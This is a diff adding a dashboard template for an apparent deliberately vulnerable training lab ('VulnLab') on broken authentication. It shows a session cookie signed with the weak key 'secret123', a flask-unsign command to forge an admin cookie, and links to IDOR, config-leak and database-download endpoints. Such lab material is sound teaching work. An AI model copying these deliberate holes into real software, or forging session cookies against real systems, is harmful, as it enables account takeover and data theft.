@@ -1,0 +1,36 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}Dashboard — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 03</div>
+  <h1>DASHBOARD</h1><span class="vuln-badge">BROKEN AUTH — WEAK SESSION</span>
+</div>
+<div class="grid-2">
+  <div class="card">
+    <div class="card-header"><span class="card-title">Session Data (exposed in cookie)</span></div>
+    <div class="card-body">
+      <div class="code-block">{{ user }}</div>
+      <p style="margin-top:1rem">Full user dict stored in session cookie, signed with weak key <code style="color:var(--red)">secret123</code>.</p>
+      <h3 style="margin-top:1rem">Forge an admin session cookie</h3>
+      <div class="code-block red">pip install flask-unsign
+
+flask-unsign --sign \
+  --cookie "{'user_id':1,'user':{'id':1,'username':'admin','role':'admin','password':'admin123','ssn':'123-45-6789','credit_card':'4111111111111111'}}" \
+  --secret secret123</div>
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><span class="card-title">Quick Exploit Links</span></div>
+    <div class="card-body">
+      <div style="display:flex;flex-direction:column;gap:.75rem;margin-top:.5rem">
+        <a href="/note/1" class="btn btn-red">📄 Admin Note (IDOR)</a>
+        <a href="/note/2" class="btn btn-amber">📄 Alice Note (IDOR)</a>
+        <a href="/user/1" class="btn btn-red">👤 Admin Profile + PII (IDOR)</a>
+        <a href="/admin" class="btn btn-green">🔐 Admin Panel</a>
+        <a href="/config" class="btn btn-red">⚙ Config Leak</a>
+        <a href="/backup" class="btn btn-red">💾 Download DB</a>
+      </div>
+    </div>
+  </div>
+</div>
+{% endblock %}
